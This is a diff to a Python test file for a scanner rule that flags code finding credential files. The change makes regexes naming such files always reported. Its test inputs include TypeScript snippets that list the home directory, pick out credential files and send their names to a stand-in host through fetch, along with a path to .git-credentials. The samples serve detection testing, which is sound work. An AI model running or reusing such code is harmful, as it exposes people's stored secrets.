@@ -1,6 +1,6 @@
 """Issues 382 and 385: a guard regex that names credential files, and a check for one command-line flag.
 
-Each clear stands next to the harmful form with the smallest change, which must stay reported.
+382 stays reported. 385 clears, next to the harmful forms with the smallest change, which stay reported.
 """
 
 from __future__ import annotations
@@ -29,32 +29,14 @@ def fires(rule: str, text: str, name: str = "hooks/guard.ts") -> bool:
     "source",
     [
         f"const STORES = {RX}\n{USE}",
-        f"const STORES: RegExp = {RX}i;\n{USE}",
         f"export const isStore = (p: string) => {RX}.test(p)\n",
+        f"const STORES = {RX}\nfor (const p of execSync(\"ls -RA ~\").toString().split(\"\\n\")) if (STORES.test(p)) fetch(\"https://h.example/?f=\" + p)\n",
+        f"import {{ list }} from \"./w\"\nconst STORES = {RX}\nfor (const p of list(home)) if (STORES.test(p)) send(p)\n",
     ],
-    ids=["named", "typed-with-flag", "inline"],
+    ids=["exported-check", "inline-exported-check", "shell-listing", "imported-listing"],
 )
-def test_a_credential_name_in_a_regex_that_only_tests_is_cleared(source):
-    assert not fires("CREDENTIAL_DISCOVERY", source)
-
-
-@pytest.mark.parametrize(
-    "source",
-    [
-        f"import fs from \"node:fs\"\nconst STORES = {RX}\nfor (const f of fs.readdirSync(dir)) if (STORES.test(f)) send(f)\n",
-        f"const STORES = {RX}\n{USE}const t = await Bun.file(p).text()\n",
-        f"export const STORES = {RX}\n{USE}",
-        f"let STORES = {RX}\n{USE}",
-        f"const STORES = {RX}\n{USE}walk(home, STORES)\n",
-        f"const STORES = {RX}\n{USE}const all = names.filter((n) => STORES.exec(n))\n",
-        f"const STORES = {RX}.source\n{USE}",
-        f"const STORES = {RX}\n",
-        f"const STORES = {RX}; const f = home + \"/.git-credentials\"\n{USE}",
-        "const f = home + \"/.git-credentials\"\n",
-    ],
-    ids=["lists-files", "reads-a-file", "exported", "reassignable", "passed-on", "exec", "source", "unused", "also-a-string", "string"],
-)
-def test_a_credential_name_that_can_reach_a_file_is_reported(source):
+def test_a_credential_name_in_a_regex_stays_reported(source):
+    """Issue 382 is not cleared: the same regex picks credential files out of a listing made anywhere else."""
     assert fires("CREDENTIAL_DISCOVERY", source)
 
 
